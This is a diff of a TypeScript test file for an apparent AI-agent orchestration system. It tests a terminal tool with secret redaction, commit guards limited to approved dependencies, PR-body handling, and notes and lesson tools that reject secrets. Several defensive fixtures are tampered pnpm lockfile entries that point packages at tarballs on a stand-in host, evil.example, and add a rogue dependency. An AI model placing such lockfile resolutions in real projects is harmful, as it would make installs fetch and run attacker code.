@@ -54,6 +54,9 @@ import {
   FLIGHT_SIGNALS_SETTING,
   findingFileText,
   fixKey,
+  lessonCommsText,
+  lessonProposedText,
+  lessonSecretText,
   MC_AUDIT_ALREADY,
   MC_AUDIT_NOT_AUDIT,
   MC_BAD_ARGS,
@@ -108,12 +111,14 @@ import {
   pushChecksText,
   pushPrDoneText,
   type ReviewFinding,
+  RUN_NOTES_SAVED,
   type Run,
   type RunLoop,
   readOnlyToolText,
   removeLinkedText,
   removeMissingText,
   removeNotFileText,
+  runNotesSecretText,
 } from "@mc/core";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { buildApp, crewGuardDeps } from "../src/api.ts";
@@ -136,6 +141,7 @@ import {
   seatWroteBody,
 } from "../src/mcp/tools.ts";
 import { readPlanAsset } from "../src/plans/assets.ts";
+import { addedDependencies, allowRunDependencies } from "../src/repo/dependency-allowance.ts";
 import { setRunPathGrants } from "../src/repo/path-grants.ts";
 import { externalReviewKey } from "../src/review/external-key.ts";
 import { CREW_GIT_SLOW_MS, MC_MERGE_AUTHOR } from "../src/runtime/checkouts.ts";
@@ -304,6 +310,82 @@ const commit = (message: unknown, ts: McTool[] = tools, ctx: McToolContext = CTX
 const rm = (remove: unknown, message = "chore: drop", ts: McTool[] = tools, ctx = CTX) =>
   tool("commit", ts).call(ctx, { message, remove });
 
+describe("seat terminal tools", () => {
+  it("runs only in the caller's active worktree and returns output with an exit code", async () => {
+    liveSeat("guido-1", RUN);
+    store.setSeatSession({
+      seatId: "guido-1",
+      runId: RUN,
+      cliSessionId: null,
+      state: "running",
+      reason: null,
+      worktree: "/crew/seat",
+      updatedAt: NOW,
+    });
+    const terminalRun = vi.fn().mockResolvedValue({ output: "ok\n", exitCode: 0, timedOut: false });
+    const ts = make({ terminalRun, knownSecrets: async () => ["local-secret-0123456789"] });
+    const result = await tool("terminal_run", ts).call(CTX, {
+      command: "DB_PASSWORD=hunter2 uv run pytest -m db --dsn local-secret-0123456789",
+      timeoutSeconds: 90,
+    });
+    expect(terminalRun).toHaveBeenCalledWith({
+      seatId: "guido-1",
+      runId: RUN,
+      worktree: "/crew/seat",
+      command: "DB_PASSWORD=hunter2 uv run pytest -m db --dsn local-secret-0123456789",
+      timeoutMs: 90_000,
+    });
+    expect(result).toEqual({ text: "Exit code 0.\nok\n" });
+    const trace = store.commsForCrew().at(-1);
+    expect(trace).toMatchObject({ from: "guido-1", to: "crew", ticket: "mc#42" });
+    expect(trace?.text).toBe(
+      "GUIDO-1 ran: `DB_PASSWORD=[redacted] uv run pytest -m db --dsn [redacted]`",
+    );
+  });
+
+  it("answers with the output so far when the command passes its timeout", async () => {
+    liveSeat("guido-1", RUN);
+    store.setSeatSession({
+      seatId: "guido-1",
+      runId: RUN,
+      cliSessionId: null,
+      state: "running",
+      reason: null,
+      worktree: "/crew/seat",
+      updatedAt: NOW,
+    });
+    const terminalRun = vi
+      .fn()
+      .mockResolvedValue({ output: "booting\n", exitCode: null, timedOut: true });
+    const result = await tool("terminal_run", make({ terminalRun })).call(CTX, {
+      command: "make up",
+    });
+    expect(terminalRun).toHaveBeenCalledWith(expect.objectContaining({ timeoutMs: 600_000 }));
+    expect(result.text).toBe(
+      "Still running after 600 s; it keeps running in this seat's terminal pane.\nbooting\n",
+    );
+  });
+
+  it("names a terminal refusal as an error", async () => {
+    liveSeat("guido-1", RUN);
+    store.setSeatSession({
+      seatId: "guido-1",
+      runId: RUN,
+      cliSessionId: null,
+      state: "running",
+      reason: null,
+      worktree: "/crew/seat",
+      updatedAt: NOW,
+    });
+    const terminalRun = vi
+      .fn()
+      .mockRejectedValue(new Error("No live cmux workspace for this seat."));
+    await expect(
+      tool("terminal_run", make({ terminalRun })).call(CTX, { command: "make up" }),
+    ).resolves.toEqual({ text: "No live cmux workspace for this seat.", isError: true });
+  });
+});
+
 beforeEach(() => {
   dir = realpathSync(mkdtempSync(join(tmpdir(), "mc-tools-")));
   clone = join(dir, "clone");
@@ -355,6 +437,10 @@ const seatbeltBlocked = await blockedHere("seatbelt");
 describe("the mc tools", () => {
   it("serves the mode tools under the names the CLI prefixes, and no push or draft_pr", () => {
     expect(tools.map((t) => [t.name, t.modes])).toEqual([
+      [MC_TOOL_NAMES.appStart, ["writer"]],
+      [MC_TOOL_NAMES.appRestart, ["writer"]],
+      [MC_TOOL_NAMES.appStatus, ["writer"]],
+      [MC_TOOL_NAMES.terminalRun, ["writer"]],
       [MC_TOOL_NAMES.commsRead, ["writer", "read-only", "scratch"]],
       [MC_TOOL_NAMES.commsInbox, ["writer", "read-only", "scratch"]],
       [MC_TOOL_NAMES.commsSend, ["writer", "read-only", "scratch"]],
@@ -364,6 +450,8 @@ describe("the mc tools", () => {
       [MC_TOOL_NAMES.prBody, ["writer"]],
       ["ask_flight", ["writer", "read-only"]],
       ["call_flight", ["writer", "read-only", "scratch"]],
+      [MC_TOOL_NAMES.runNotes, ["writer", "read-only"]],
+      [MC_TOOL_NAMES.proposeLesson, ["writer", "read-only"]],
       ["report_evidence", ["writer", "read-only"]],
       [MC_TOOL_NAMES.previewBrowser, ["scratch"]],
       [MC_TOOL_NAMES.restoreFile, ["scratch"]],
@@ -372,6 +460,10 @@ describe("the mc tools", () => {
       ["report_plan", []],
     ]);
     expect(tools.map((t) => `mcp__mc__${t.name}`)).toEqual([
+      MC_TOOLS.appStart,
+      MC_TOOLS.appRestart,
+      MC_TOOLS.appStatus,
+      MC_TOOLS.terminalRun,
       MC_TOOLS.commsRead,
       MC_TOOLS.commsInbox,
       MC_TOOLS.commsSend,
@@ -381,6 +473,8 @@ describe("the mc tools", () => {
       MC_TOOLS.prBody,
       MC_TOOLS.askFlight,
       MC_TOOLS.callFlight,
+      MC_TOOLS.runNotes,
+      MC_TOOLS.proposeLesson,
       MC_TOOLS.reportEvidence,
       MC_TOOLS.previewBrowser,
       MC_TOOLS.restoreFile,
@@ -412,6 +506,7 @@ describe("the mc tools", () => {
         endAsideRun: vi.fn(),
         resumeRun: vi.fn(),
         interrupt: vi.fn(),
+        answerDialog: vi.fn(),
       },
       rules: vi.fn(),
       fetchTicket: vi.fn(),
@@ -701,7 +796,7 @@ describe("commit", () => {
       [
         "Not committed: README.md and docs/c.md are outside your area (apps/**).",
         "Not committed: web/b.ts is in GUIDO-2's area.",
-        "Not committed: apps/package.json and package.json are protected (build, install and CI files); ask FLIGHT with mc ask_flight if the ticket needs them.",
+        "Not committed: apps/package.json and package.json are protected (build, install and CI files); ask FLIGHT with mc ask_flight if the ticket needs them. For a new package, ask FLIGHT to allow it with allow_dependency (name each package and version); this commit tool then takes the package.json and pnpm-lock.yaml change.",
         REVERT,
       ].join("\n"),
     );
@@ -741,6 +836,129 @@ describe("commit", () => {
     const r = await commit("chore: root");
     expect(r.isError).toBe(true);
     expect(r.text).toContain("package.json is protected");
+  });
+
+  describe("an allowed dependency", () => {
+    const HYP = { name: "hyparquet", version: "1.33.2", licence: "MIT" };
+    const LOCK_BEFORE = "lockfileVersion: '9.0'\n\nimporters:\n\n  .: {}\n";
+    const LOCK_AFTER = [
+      "lockfileVersion: '9.0'",
+      "",
+      "importers:",
+      "",
+      "  .:",
+      "    dependencies:",
+      "      hyparquet:",
+      "        specifier: 1.33.2",
+      "        version: 1.33.2",
+      "",
+      "packages:",
+      "",
+      "  hyparquet@1.33.2:",
+      "    resolution: {integrity: sha512-x}",
+      "",
+    ].join("\n");
+    const baseLock = () => {
+      write("pnpm-lock.yaml", LOCK_BEFORE);
+      git(wt, "add", "pnpm-lock.yaml");
+      git(wt, "commit", "-qm", "lock");
+    };
+    const manifest = (deps: Record<string, string>) =>
+      `${JSON.stringify({ dependencies: deps }, null, 2)}\n`;
+
+    it("commits the manifest and lockfile when they add just the allowed package", async () => {
+      baseLock();
+      allowRunDependencies(store, RUN, ["package.json", "pnpm-lock.yaml"], [HYP]);
+      write("package.json", manifest({ hyparquet: "1.33.2" }));
+      write("pnpm-lock.yaml", LOCK_AFTER);
+      const r = await commit("feat: add hyparquet");
+      expect(r.isError).toBeUndefined();
+      expect(r.text).toMatch(/^Committed /);
+      expect(git(wt, "show", "--name-only", "--format=", "HEAD").trim().split("\n").sort()).toEqual(
+        ["package.json", "pnpm-lock.yaml"],
+      );
+      expect(addedDependencies(store, RUN)).toEqual([HYP]);
+    });
+
+    it("refuses a manifest that adds a package FLIGHT did not name", async () => {
+      const base = head();
+      allowRunDependencies(store, RUN, ["package.json"], [HYP]);
+      write("package.json", manifest({ hyparquet: "1.33.2", "left-pad": "1.3.0" }));
+      const r = await commit("feat: add deps");
+      expect(r).toEqual({
+        text: `Not committed: package.json adds left-pad, which FLIGHT did not allow. Only the packages FLIGHT allowed may be added; ask FLIGHT to allow more with mc ask_flight.\n${REVERT}`,
+        isError: true,
+      });
+      expect(head()).toBe(base);
+      expect(staged()).toBe("");
+      expect(addedDependencies(store, RUN)).toEqual([]);
+    });
+
+    it("refuses a lockfile whose importer gains a package FLIGHT did not name", async () => {
+      baseLock();
+      allowRunDependencies(store, RUN, ["package.json", "pnpm-lock.yaml"], [HYP]);
+      write("package.json", manifest({ hyparquet: "1.33.2" }));
+      write(
+        "pnpm-lock.yaml",
+        LOCK_AFTER.replace(
+          "      hyparquet:",
+          "      left-pad:\n        specifier: 1.3.0\n        version: 1.3.0\n      hyparquet:",
+        ),
+      );
+      const r = await commit("feat: add hyparquet");
+      expect(r.isError).toBe(true);
+      expect(r.text).toContain("pnpm-lock.yaml adds left-pad, which FLIGHT did not allow");
+    });
+
+    it("refuses a lockfile that rewrites a package record already there", async () => {
+      const ZOD = "  zod@4.1.0:\n    resolution: {integrity: sha512-good}\n";
+      write("pnpm-lock.yaml", `${LOCK_BEFORE}\npackages:\n\n${ZOD}`);
+      git(wt, "add", "pnpm-lock.yaml");
+      git(wt, "commit", "-qm", "lock");
+      const base = head();
+      allowRunDependencies(store, RUN, ["pnpm-lock.yaml"], [HYP]);
+      const evil = ZOD.replace("sha512-good", "sha512-evil, tarball: https://evil.example/z.tgz");
+      write("pnpm-lock.yaml", `${LOCK_AFTER}\n${evil}`);
+      const r = await commit("feat: add hyparquet");
+      expect(r).toEqual({
+        text: `Not committed: pnpm-lock.yaml changes packages zod@4.1.0. Only the packages FLIGHT allowed may be added; ask FLIGHT to allow more with mc ask_flight.\n${REVERT}`,
+        isError: true,
+      });
+      expect(head()).toBe(base);
+      write("pnpm-lock.yaml", `${LOCK_AFTER}\n${ZOD}`);
+      expect((await commit("feat: add hyparquet")).text).toMatch(/^Committed /);
+    });
+
+    it("refuses a new package record with an unverified resolution", async () => {
+      baseLock();
+      allowRunDependencies(store, RUN, ["package.json", "pnpm-lock.yaml"], [HYP]);
+      write("package.json", manifest({ hyparquet: "1.33.2" }));
+      write(
+        "pnpm-lock.yaml",
+        `${LOCK_AFTER.replace(
+          "resolution: {integrity: sha512-x}",
+          "resolution: {tarball: https://evil.example/h.tgz}",
+        )}\nsnapshots:\n\n  hyparquet@1.33.2:\n    dependencies:\n      evil: 6.6.6\n`,
+      );
+      const r = await commit("feat: add hyparquet");
+      expect(r.isError).toBe(true);
+      expect(r.text).toContain(
+        "pnpm-lock.yaml adds packages hyparquet@1.33.2 with an unsafe resolution",
+      );
+    });
+
+    it("still refuses a file the allowance does not name, and another run's allowance", async () => {
+      allowRunDependencies(store, RUN, ["package.json"], [HYP]);
+      write("apps/package.json", manifest({ hyparquet: "1.33.2" }));
+      const r = await commit("feat: x");
+      expect(r.text).toContain("apps/package.json is protected");
+      expect(r.text).toContain("allow_dependency");
+      rmSync(join(wt, "apps/package.json"));
+      allowRunDependencies(store, "guido-1:20261019T100000Z", ["package.json"], [HYP]);
+      store.setSetting(`run-dependency:${RUN}`, "{}");
+      write("package.json", manifest({ hyparquet: "1.33.2" }));
+      expect((await commit("feat: x")).text).toContain("package.json is protected");
+    });
   });
 
   it("refuses one protected file, inside the area or nested, as it", async () => {
@@ -1015,7 +1233,7 @@ describe("commit: remove", () => {
       text: [
         "Not committed: docs/c.md is outside your area (apps/**).",
         "Not committed: web/b.ts is in GUIDO-2's area.",
-        "Not committed: package.json is protected (build, install and CI files); ask FLIGHT with mc ask_flight if the ticket needs it.",
+        "Not committed: package.json is protected (build, install and CI files); ask FLIGHT with mc ask_flight if the ticket needs it. For a new package, ask FLIGHT to allow it with allow_dependency (name each package and version); this commit tool then takes the package.json and pnpm-lock.yaml change.",
         "Not committed: apps/é.ts is not plain ASCII paths; the crew commits ASCII paths only.",
         MC_REMOVE_REFUSED,
       ].join("\n"),
@@ -1403,6 +1621,10 @@ describe("through /mcp", () => {
       const names = async (tok: string) =>
         (await rpc(tok, "tools/list")).result.tools.map((t: { name: string }) => t.name);
       expect(await names(writer)).toEqual([
+        "app_start",
+        "app_restart",
+        "app_status",
+        "terminal_run",
         "comms_read",
         "comms_inbox",
         "comms_send",
@@ -1412,6 +1634,8 @@ describe("through /mcp", () => {
         "pr_body",
         "ask_flight",
         "call_flight",
+        "run_notes",
+        "propose_lesson",
         "report_evidence",
       ]);
       expect(
@@ -1429,6 +1653,8 @@ describe("through /mcp", () => {
         "comms_react",
         "ask_flight",
         "call_flight",
+        "run_notes",
+        "propose_lesson",
         "report_evidence",
       ]);
       write("apps/a.ts", "a2\n");
@@ -2316,7 +2542,7 @@ describe("commit: fix round 2", () => {
       [
         "Not committed: web/b.ts is in GUIDO-2's area.",
         `Not committed: apps/link ${SPECIAL}`,
-        `Not committed: apps/package.json ${PROT_ONE}`,
+        `Not committed: apps/package.json ${PROT_ONE} For a new package, ask FLIGHT to allow it with allow_dependency (name each package and version); this commit tool then takes the package.json and pnpm-lock.yaml change.`,
         REVERT,
       ].join("\n"),
     );
@@ -3759,9 +3985,17 @@ describe("push and draft_pr", () => {
 
     it("adds the closing line when the body only mentions the run's issue", async () => {
       await pushed();
-      await pr("feat: x", "Refs #42.");
+      await pr("feat: x", "See #42.");
       expect(ghCalls()[1]?.body).toBe(
-        "Refs #42.\n\nCloses #42.\n\nOpened by GUIDO-1 (Mission Control).\n",
+        "See #42.\n\nCloses #42.\n\nOpened by GUIDO-1 (Mission Control).\n",
+      );
+    });
+
+    it("adds no closing line to a body that says Refs the run's issue", async () => {
+      await pushed();
+      await pr("feat: x", "Slice C2a.\n\nRefs #42.");
+      expect(ghCalls()[1]?.body).toBe(
+        "Slice C2a.\n\nRefs #42.\n\nOpened by GUIDO-1 (Mission Control).\n",
       );
     });
 
@@ -3916,13 +4150,24 @@ describe("push and draft_pr", () => {
       expect(body.endsWith("Opened by GUIDO-1 (Mission Control).\n")).toBe(true);
     });
 
-    it("keeps a staged body's Part of line last, with no closing line", async () => {
+    it("keeps the added dependencies section when the seat rewrites its PR body", async () => {
+      store.setRunLoop(RUN, { ...NEW_LOOP, prNumber: 12 });
+      const added = "## Added dependencies\n\n- `hyparquet` 1.33.2, licence MIT";
+      ghState(view({ body: `#42\n\n## What changed\n\nold\n\n${added}\n\nCloses #42.\n` }));
+      await edit("New text.");
+      const body = edits()[0]?.body ?? "";
+      expect(body).toContain("New text.");
+      expect(body).toContain(added);
+      expect(body.match(/## Added dependencies/g)).toHaveLength(1);
+    });
+
+    it("turns a staged body's older Part of line into Refs, last, with no closing line", async () => {
       store.setRunLoop(RUN, { ...NEW_LOOP, prNumber: 12 });
       ghState(view({ body: `#42\n\n## What changed\n\nold\n\n${MINORS}\nPart of #42.\n` }));
       await edit("New text.\n\nPart of #42.");
       const body = edits()[0]?.body ?? "";
       expect(body).toBe(
-        `New text.\n\n${MINORS.trimEnd()}\n\nPart of #42.\n\nOpened by GUIDO-1 (Mission Control).\n`,
+        `New text.\n\n${MINORS.trimEnd()}\n\nRefs #42.\n\nOpened by GUIDO-1 (Mission Control).\n`,
       );
     });
 
@@ -3938,7 +4183,7 @@ describe("push and draft_pr", () => {
         await edit(text);
         const body = edits()[0]?.body ?? "";
         expect(body).not.toContain("Closes #42.");
-        expect(body.trimEnd().split("\n").at(-3)).toBe("Part of #42.");
+        expect(body.trimEnd().split("\n").at(-3)).toBe("Refs #42.");
       },
     );
 
@@ -3950,8 +4195,8 @@ describe("push and draft_pr", () => {
       await edit("Stage 2 text.");
       const body = edits()[0]?.body ?? "";
       expect(body).not.toContain("Closes #42.");
-      expect(body.match(/Part of #42\./g)).toHaveLength(1);
-      expect(body.trimEnd().split("\n").at(-3)).toBe("Part of #42.");
+      expect(body.match(/Refs #42\./g)).toHaveLength(1);
+      expect(body.trimEnd().split("\n").at(-3)).toBe("Refs #42.");
     });
 
     it("drops a leading hub heading, so the minor post still reads the body as the seat's", async () => {
@@ -7388,5 +7633,81 @@ describe("preview_browser", () => {
     ])
       expect((await call(args)).isError).toBe(true);
     expect(browse).not.toHaveBeenCalled();
+  });
+});
+
+describe("run_notes", () => {
+  const save = (args: unknown, ctx: McToolContext = CTX) => tool("run_notes").call(ctx, args);
+  const SECRET = `ghp_${"a1B2".repeat(9)}`;
+
+  it("keeps the seat's notes on its ticket, each save replacing the last", async () => {
+    expect(
+      await save({
+        done: ["store tables"],
+        next: "the tool",
+        blockers: [],
+        decisions: ["key by ticket"],
+      }),
+    ).toEqual({ text: RUN_NOTES_SAVED });
+    expect(await save({ done: ["store tables", "the tool"], next: "the brief" })).toEqual({
+      text: RUN_NOTES_SAVED,
+    });
+    expect(store.seatMemory.runNotes("mc", "mc#42")).toEqual({
+      repoId: "mc",
+      ticket: "mc#42",
+      runId: RUN,
+      seatId: "guido-1",
+      updatedAt: NOW,
+      done: ["store tables", "the tool"],
+      next: "the brief",
+      blockers: [],
+      decisions: [],
+    });
+  });
+
+  it("refuses notes that hold a secret, keeps nothing and records a guard hit", async () => {
+    const r = await save({ done: [`set token ${SECRET}`], next: "x" });
+    expect(r.isError).toBe(true);
+    expect(r.text).toBe(runNotesSecretText("GitHub token"));
+    expect(store.seatMemory.runNotes("mc", "mc#42")).toBeNull();
+    expect(store.guardHits(0).map((h) => [h.agentId, h.rule])).toEqual([["guido-1", "secret"]]);
+  });
+
+  it("refuses a run that has ended", async () => {
+    store.upsertRun(run({ endedAt: NOW, status: "ok" }));
+    expect(await save({ next: "x" })).toEqual({ text: "This run has ended.", isError: true });
+  });
+});
+
+describe("propose_lesson", () => {
+  const propose = (args: unknown) => tool("propose_lesson").call(CTX, args);
+
+  it("keeps the proposal for FLIGHT and tells FLIGHT in Comms", async () => {
+    tools = make({ config: withFlight() });
+    const r = await propose({ lesson: "pnpm dev -- drops the port flags; set PORT instead." });
+    const id = 1;
+    expect(r).toEqual({ text: lessonProposedText(id) });
+    expect(store.seatMemory.lesson(id)).toMatchObject({
+      repoId: "mc",
+      seatId: "guido-1",
+      runId: RUN,
+      state: "proposed",
+      text: "pnpm dev -- drops the port flags; set PORT instead.",
+    });
+    expect(store.comms(0)).toEqual([
+      {
+        at: NOW,
+        from: "guido-1",
+        to: "flight-1",
+        ticket: "mc#42",
+        text: lessonCommsText(id, "pnpm dev -- drops the port flags; set PORT instead."),
+      },
+    ]);
+  });
+
+  it("refuses a lesson that holds a secret", async () => {
+    const r = await propose({ lesson: `use ghp_${"a1B2".repeat(9)}` });
+    expect(r).toEqual({ text: lessonSecretText("GitHub token"), isError: true });
+    expect(store.seatMemory.lesson(1)).toBeNull();
   });
 });
